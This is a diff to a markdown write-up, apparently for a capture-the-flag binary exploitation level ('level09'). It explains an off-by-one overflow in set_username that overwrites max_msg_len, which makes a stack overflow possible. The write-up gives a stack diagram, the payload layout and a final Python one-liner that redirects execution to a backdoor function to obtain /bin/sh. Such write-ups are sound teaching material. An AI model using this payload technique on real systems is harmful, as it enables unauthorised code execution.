@@ -37,6 +37,21 @@ i found :
     1 The function runs fgets, waiting for input, and saves it into the local buffer.
     2 The function then runs system(buffer)
 
+so this is the point i need to run secret_backdoor by override program behavior,
+and pass "/bin/sh" on stdin
+since even if:
+
+```bash
+    PIE enabled
+```
+
+```bash
+cat /proc/sys/kernel/randomize_va_space
+0
+```
+
+wich mean the OS do not support address randomisation
+
 ## main:
     the main function only do:
 
@@ -147,7 +162,7 @@ i found :
     so: 
     set_username clears a 128-byte local stack buffer,
     reads up to 128 bytes of user input into it via fgets,
-    and then executes a loop that copies that data byte-by-byte into the structure's username field
+    and then executes a loop that copies that data byte by byte into the structure's username field
 
 ## handle_msg:
 
@@ -196,8 +211,8 @@ i can now see the loop constraint allows 41 iterations,
 index 40 writes directly past the 40 byte boundary of the username array.
 This index lands squarely on top of the msg_struct->max_msg_len integer.
 
-+-----------------------------------------------------------+
-|               Saved Return Address (RET)                  |  <- Highest Address
++-----------------------------------------------------------+  <- Highest Address
+|               Saved Return Address (RET)                  |
 | (Points back to main() -- Target for Control Redirection) |
 +-----------------------------------------------------------+
 |                Saved Frame Pointer (RBP)                  |
@@ -223,7 +238,7 @@ This index lands squarely on top of the msg_struct->max_msg_len integer.
 +-----------------------------------------------------------+  <- Lowest Address (RSP)
 
 so The normal limit value of max_msg_len is overwritten by whatever character byte
-sat at position 40 in your input string (for example, a byte value like \xff or 255).
+sat at position 40 in my input string (for example, a byte value like \xff of 255).
 
 The Message Input (Second Prompt)
 
@@ -234,11 +249,11 @@ so the payload will be :
 
 ```bash
     username    : "A" * 40 + "\xff"(1 bytes to override max_msg_len) + "\n"
-    msg         : "A" * (140 + 40 + 4 + 8 + 8) + "0x000055555555488c" + "/bin/sh"
+    msg         : "A" * (140 + 40 + 4 + 8 + 8) + "0x000055555555488c" + "/bin/sh" + "\n"
 ```
 
 finally:
 
 ```bash
-(python -c 'print("A" * 40 + "\xff" + "\n" + "A" * 200 + "\x8c\x48\x55\x55\x55\x55\x00\x00" + "\n" + "/bin/sh")'; cat) | ./level09
+(python -c 'print("A" * 40 + "\xff" + "\n" + "A" * 200 + "\x8c\x48\x55\x55\x55\x55\x00\x00" + "\n" + "/bin/sh" + "\n")'; cat) | ./level09
 ```
